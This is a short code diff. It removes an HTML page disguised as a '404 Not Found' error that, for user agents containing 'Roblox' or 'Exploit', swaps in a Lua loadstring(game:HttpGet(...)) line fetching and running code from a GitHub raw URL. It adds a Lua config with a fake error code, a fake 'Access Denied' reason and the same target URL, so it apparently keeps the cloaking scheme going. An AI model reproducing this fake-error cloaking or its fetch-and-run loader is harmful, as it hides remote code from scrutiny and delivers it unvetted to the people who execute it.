@@ -1,16 +1,6 @@
-<!DOCTYPE html>
-<html>
-<head>
-    <title>404 Not Found</title>
-</head>
-<body>
-    <h1>404 Not Found</h1>
-    <p>The requested URL was not found on this server.</p>
-
-    <script>
-        if (navigator.userAgent.includes("Roblox") || navigator.userAgent.includes("Exploit")) {
-            document.body.innerHTML = 'loadstring(game:HttpGet("https://raw.githubusercontent.com/zjjj5822-boop/Raw-Store/refs/heads/main/Data%20Roblox%20studio%20dev"))()';
-        }
-    </script>
-</body>
-</html>
+return {
+    enabled = true,
+    fake_code = "404 Not Found",
+    fake_reason = "Access Denied",
+    target_url = "https://raw.githubusercontent.com/zjjj5822-boop/Raw-Store/refs/heads/main/Data%20Roblox%20studio%20dev"
+}
